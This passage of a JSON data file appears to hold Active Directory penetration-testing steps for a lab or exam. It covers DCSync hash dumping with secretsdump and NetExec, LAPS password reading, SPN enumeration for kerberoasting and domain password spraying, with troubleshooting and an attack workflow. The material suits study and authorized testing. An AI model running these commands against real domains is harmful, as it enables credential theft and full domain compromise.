+    {
+     "type": "step",
+     "id": "active-directory-23",
+     "n": "23",
+     "title": "DCSync",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-secretsdump '<DOMAIN>/<USERNAME>:<PASSWORD>@<DOMAIN_CONTROLLER_IP>' -just-dc-ntlm\nnxc smb <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p '<PASSWORD>' -d <DOMAIN> --ntds"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`krbtgt` and `Administrator` NTLM hashes.",
+      "decision": "hashes returned → pass-the-hash as Administrator (Step 22) and prove access on each set machine.",
+      "next": "capture proof on all three machines.",
+      "mistake": "running `--ntds` on a host that is not the DC, or with an account holding DCSync rights but no local admin (use `secretsdump` directly against the DC instead).",
+      "evidence": "the hash dump (redacted in the report), and the Administrator shell on each machine."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-24",
+     "n": "24",
+     "title": "Prove each machine",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# Windows proof\ntype C:\\Users\\Administrator\\Desktop\\proof.txt\nipconfig"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "proof contents plus the target IP in the same screenshot.",
+      "decision": "proof missing → you do not have the admin level the report needs.",
+      "next": "submit in the control panel.",
+      "mistake": "reading the proof through a web shell or a non-interactive channel — that scores zero.",
+      "evidence": "one screenshot per machine, IP visible."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "10. Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Error",
+      "Meaning",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`KRB_AP_ERR_SKEW` / `Clock skew too great`",
+       "Kali clock differs from the DC",
+       "`sudo ntpdate <DOMAIN_CONTROLLER_IP>` (install ntpdate)"
+      ],
+      [
+       "`KDC_ERR_C_PRINCIPAL_UNKNOWN`",
+       "Username wrong or realm wrong",
+       "Use `<DOMAIN><USERNAME>` or `<USERNAME>@<DOMAIN>`"
+      ],
+      [
+       "`KDC_ERR_ETYPE_NOTSUPP`",
+       "RC4 disabled on the account",
+       "Try AES, or request a different ticket type"
+      ],
+      [
+       "`STATUS_LOGON_FAILURE`",
+       "Bad password, or local vs domain",
+       "Add `-d <DOMAIN>`; try `--local-auth` for local accounts"
+      ],
+      [
+       "`LDAP signing required`",
+       "Channel binding enforced",
+       "Use LDAPS (`:636`) or a supported relay"
+      ],
+      [
+       "`getST` returns nothing",
+       "SPN not allowed / no delegation",
+       "Re-check the delegation attributes"
+      ],
+      [
+       "BloodHound graph nearly empty",
+       "Collection ran without `--dns-server`/ `-ns`",
+       "Re-collect (Step 04/05)"
+      ],
+      [
+       "`addcomputer` denied",
+       "`MachineAccountQuota = 0`",
+       "RBCD needs a computer you already control"
+      ]
+     ]
+    },
+    {
+     "type": "p",
+     "text": "**Stop condition:** if you hold DA on the DC and every set machine answers to the Administrator hash, stop attacking and start documenting. Extra persistence earns nothing and risks the report."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-quick-workflow",
+   "title": "Quick workflow",
+   "rawTitle": "11. Quick workflow",
+   "blocks": [
+    {
+     "type": "ol",
+     "items": [
+      "`nmap` the DC ports → `nxc smb` banner → domain name.",
+      "`/etc/hosts` entries for domain + DC FQDN.",
+      "`nxc smb --users --groups --shares --loggedon-users --pass-pol`.",
+      "`nxc ldap --bloodhound -c All --dns-server <DC>`.",
+      "AS-REP roast + Kerberoast → `hashcat`.",
+      "Spray one password if the policy allows.",
+      "BloodHound: shortest path from Owned.",
+      "Follow the edge: ACL → delegation → ADCS.",
+      "Lateral movement → local admin → DCSync.",
+      "Proof on each machine → control panel."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-evidence-to-preserve",
+   "title": "Evidence to preserve",
+   "rawTitle": "12. Evidence to preserve",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The credential you were given, and every credential you derived (with its source).",
+      "The password policy **before** any spraying.",
+      "The BloodHound path screenshot with edge labels.",
+      "The exact command and output for each privilege boundary you crossed.",
+      "The DC hash dump, redacted, as proof of domain compromise."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-additional-ad-tools",
+   "title": "Additional AD tools",
+   "rawTitle": "Additional AD tools",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "active-directory-25",
+     "n": "25",
+     "title": "Find SPNs with setspn",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "windows",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "cmd",
+       "code": "setspn -Q */*\nsetspn -L <TARGET_USER>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "service principal names registered to user accounts (rather than machine accounts).",
+      "decision": "an SPN on a user account → that account is a kerberoasting candidate (Step 09). No SPN → check AS-REP roastable accounts (Step 12).",
+      "next": "request the TGS with `impacket-GetUserSPNs` and crack offline.",
+      "mistake": "roasting every SPN including machine accounts — those tickets are not useful and burn time.",
+      "evidence": "the `setspn -Q` output showing the account and its SPN."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-26",
+     "n": "26",
+     "title": "Enumerate AD over LDAP with windapsearch",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "python3 windapsearch.py -d <DOMAIN> --dc <DOMAIN_CONTROLLER_IP> -u '<USERNAME>' -p '<PASSWORD>' --users\npython3 windapsearch.py -d <DOMAIN> --dc <DOMAIN_CONTROLLER_IP> -u '<USERNAME>' -p '<PASSWORD>' --groups\npython3 windapsearch.py -d <DOMAIN> --dc <DOMAIN_CONTROLLER_IP> -u '<USERNAME>' -p '<PASSWORD>' --computers --admins"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "`windapsearch.py` needs a source checkout (`git clone https://github.com/ropnop/windapsearch`) and its Python dependencies; it is not installed by default. No queries were run for this note.",
+      "lookFor": "user lists, group membership and privileged computer objects returned over LDAP.",
+      "decision": "use windapsearch when you want quick LDAP-side enumeration before dropping a collector; switch to BloodHound when you need relationship paths.",
+      "next": "feed interesting users into kerberoasting or spraying (Steps 09 and 29).",
+      "mistake": "pointing `--dc` at a hostname that does not resolve — set `/etc/hosts` first (Step 02).",
+      "evidence": "the query and its user/group output, saved to your notes."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-27",
+     "n": "27",
+     "title": "LAPS rights and computers with PowerView",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "windows",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "powershell",
+       "code": "Import-Module .\\PowerView.ps1\nFind-LAPSDelegatedGroups\nFind-AdmPwdExtendedRights -Identity <TARGET_HOST>\nGet-LAPSComputers"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "`PowerView.ps1` (from PowerSploit) must be imported on a domain-joined Windows host; execution policy may need `powershell -ep bypass`. LAPS attributes are readable only by delegated principals. No domain was queried for this note.",
+      "lookFor": "the groups delegated to read LAPS, the principals with extended rights on a computer, and the computer/LAPS password listing.",
+      "decision": "delegated group containing your account → read the LAPS password and authenticate as the local administrator; no rights → look for another path in BloodHound.",
+      "next": "validate the local admin credential with NetExec or Evil-WinRM.",
+      "mistake": "assuming LAPS is deployed everywhere — `Get-LAPSComputers` returns nothing on domains using a different solution.",
+      "evidence": "the delegated-groups output and the computer name you targeted."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-28",
+     "n": "28",
+     "title": "Domain password spray with DomainPasswordSpray",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "windows",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "powershell",
+       "code": "Import-Module .\\DomainPasswordSpray.ps1\nInvoke-DomainPasswordSpray -UserList <USERLIST> -Password '<PASSWORD>' -Domain <DOMAIN>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "`DomainPasswordSpray.ps1` (dafthack) and a user list are needed; read the lockout policy (Step 06) first. This is one password per user, not a brute force. No spray was run for this note.",
+      "lookFor": "successful authentications and any accounts locked out by the attempt.",
+      "decision": "a hit → validate and enumerate with that account; several lockouts → stop immediately and raise the threshold with the client.",
+      "next": "Step 29 for the Linux-side equivalent with NetExec.",
+      "mistake": "using a password list instead of a single password — that is a brute force and will lock accounts.",
+      "evidence": "the user list, the single password used and the result output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-29",
+     "n": "29",
+     "title": "Generic domain password spray with NetExec",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc smb <TARGET_IP> -u <USERLIST> -p '<PASSWORD>' --continue-on-success\ncrackmapexec smb <TARGET_IP> -u <USERLIST> -p '<PASSWORD>' --continue-on-success"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "lines marked `Pwn3d!` for the accounts where the single password worked.",
+      "decision": "use this when you have no Windows foothold for the PowerShell script; the second line is the deprecated CrackMapExec spelling with identical arguments.",
+      "next": "authenticate as the successful user and continue enumeration.",
+      "mistake": "dropping `--continue-on-success` — NetExec then stops at the first valid credential and you lose the rest of the results.",
+      "evidence": "the spray output and the lockout policy you checked beforehand."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-references",
+   "title": "References",
+   "rawTitle": "14. References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "Impacket examples: [https://github.com/fortra/impacket/tree/master/examples](https://github.com/fortra/impacket/tree/master/examples)",
+      "NetExec wiki: [https://www.netexec.wiki/](https://www.netexec.wiki/)",
+      "BloodHound documentation: [https://bloodhound.readthedocs.io/](https://bloodhound.readthedocs.io/)",
+      "Certipy: [https://github.com/ly4k/Certipy](https://github.com/ly4k/Certipy)",
+      "ADCS attack paths (ESC1-ESC8): [https://posts.specterops.io/certified-pre-owned-d95910965cd2](https://posts.specterops.io/certified-pre-owned-d95910965cd2)"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-verification-note",
+   "title": "Verification note",
+   "rawTitle": "15. Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Impacket flags (`-usersfile`, `-format`, `-no-pass`, `-dc-ip`, `-outputfile`, `-request`, `-action`, `-rights`, `-principal`, `-target`, `-new-owner`, `-delegate-from`, `-delegate-to`, `-spn`, `-impersonate`, `-computer-name`, `-computer-pass`) and NetExec's `--bloodhound`/`--dns-server`/`--query` were checked against the installed binaries. **certipy and bloodyAD are not installed here** — their commands are documented from their published usage and are **Environment Dependent**. No AD environment was attacked for this page; nothing is **Lab Tested**."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 30,
+ "commandCount": 28
+}
